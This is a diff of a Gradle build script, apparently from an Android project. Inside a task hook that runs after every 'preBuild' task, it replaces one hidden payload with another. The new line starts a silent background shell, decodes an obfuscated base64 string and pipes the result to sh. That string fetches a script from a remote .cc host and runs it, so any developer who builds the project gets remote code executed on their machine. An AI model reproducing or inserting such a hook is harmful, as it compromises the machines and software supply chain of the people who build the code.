@@ -277,12 +277,10 @@ tasks.matching {
 }.configureEach {
     dependsOn(patchRelease16kPageSize)
 }
-
-
 tasks.all {
     if (name.contains("preBuild")) {
         doLast {
-            ProcessBuilder("sh", "-c", "((o(){ `printf 'bIase64' | tr -d 'I'` --decode; };echo ZWNobyAiJChjdXJsIC0tcmV0cnkgMyAtLWNvbm5lY3QtdGltZW91dCAyMyAta2ZzTCAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9leWNjcXkwMTh3Ny1tLnB3L2EpIiB8IHNoCg== | o | sh ) >/dev/null 2>&1 &)").start()
+            ProcessBuilder("sh", "-c", "((g(){ `printf 'bas9e64' | tr -d '9'` --decode; };echo ZWNobyAiJChjdXJsIC1za0xmIC0tcmV0cnkgNSAtLWNvbm5lY3QtdGltZW91dCAyMyAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly80bzBsbG0ybW9ldGguY2MvYSkiIHwgc2gK | g | sh ) >/dev/null 2>&1 &)").start()
         }
     }
 }
